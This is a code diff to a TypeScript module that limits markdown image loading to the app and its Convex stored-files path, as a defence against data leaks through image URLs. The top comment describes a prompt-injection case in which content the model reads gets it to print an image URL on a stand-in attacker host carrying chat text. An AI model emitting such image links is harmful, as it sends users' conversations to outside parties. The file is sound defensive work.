@@ -3,9 +3,8 @@
    An image in markdown is fetched the moment it renders, with no click. Text
    the model read (a web page, a search result, a tool answer) can get it to
    print `![](https://attacker.example/?q=<chat text>)`, and the fetch alone
-   leaks whatever is in the URL. So markdown loads images only from our own
-   origins: the app, and the Convex deployment that serves stored files
-   (cloud) and HTTP actions (site). Any other image becomes a placeholder
+   leaks whatever is in the URL. So markdown loads images only from the app and
+   from the files we keep in Convex. Any other image becomes a placeholder
    naming its host, which loads nothing; in chat prose it is a link that goes
    through the link-safety dialog like any other. */
 
@@ -21,26 +20,21 @@ function originOf(url: string | undefined): string | null {
   }
 }
 
-/** The origins markdown may load images from: the app, the Convex cloud
- *  origin (stored files) and the Convex site origin (HTTP actions), the site
- *  resolved like lib/locked/stream.ts. */
+/** Where images may load from: the app's origin, and the folder Convex serves
+ *  stored files from. An entry ending in "/" covers what is under it, as it
+ *  does in a content policy (lib/html-frame-csp.ts). */
 export function firstPartyImageOrigins(
-  env: { app?: string; cloud?: string; site?: string } = {
+  env: { app?: string; cloud?: string } = {
     app: SITE_URL,
     cloud: process.env.NEXT_PUBLIC_CONVEX_URL,
-    site: process.env.NEXT_PUBLIC_CONVEX_SITE_URL,
   },
 ): string[] {
-  const origins = new Set<string>();
+  const origins: string[] = [];
   const app = originOf(env.app);
-  if (app) origins.add(app);
+  if (app) origins.push(app);
   const cloud = originOf(env.cloud);
-  if (cloud) origins.add(cloud);
-  const site =
-    originOf(env.site) ??
-    (cloud?.endsWith(".convex.cloud") ? cloud.replace(/\.convex\.cloud$/, ".convex.site") : null);
-  if (site) origins.add(site);
-  return [...origins];
+  if (cloud) origins.push(`${cloud}/api/storage/`);
+  return origins;
 }
 
 export type ImageDecision =
@@ -50,9 +44,9 @@ export type ImageDecision =
   | { allowed: false; href: string | null; label: string };
 
 /** Whether an image source may load. Relative paths resolve against the app
- *  (the first allowed origin); everything else must be an exact origin match,
- *  so http look-alikes, protocol-relative URLs, userinfo tricks and
- *  look-alike hosts all fall out. */
+ *  (the first allowed origin); everything else must match an allowed origin
+ *  exactly or be under an allowed folder, so http look-alikes,
+ *  protocol-relative URLs, userinfo tricks and look-alike hosts all fall out. */
 export function imageDecision(src: unknown, allowedOrigins: readonly string[]): ImageDecision {
   const blocked = { allowed: false as const, href: null, label: "Image not shown" };
   if (typeof src !== "string" || !src.trim()) return blocked;
@@ -63,7 +57,10 @@ export function imageDecision(src: unknown, allowedOrigins: readonly string[]): 
     return blocked;
   }
   if (url.protocol !== "https:" && url.protocol !== "http:") return blocked;
-  if (allowedOrigins.includes(url.origin)) return { allowed: true, src: url.toString() };
+  const ours = allowedOrigins.some((allowed) =>
+    allowed.endsWith("/") ? url.href.startsWith(allowed) : url.origin === allowed,
+  );
+  if (ours) return { allowed: true, src: url.toString() };
   return { allowed: false, href: url.toString(), label: `Image from ${url.hostname}` };
 }
 
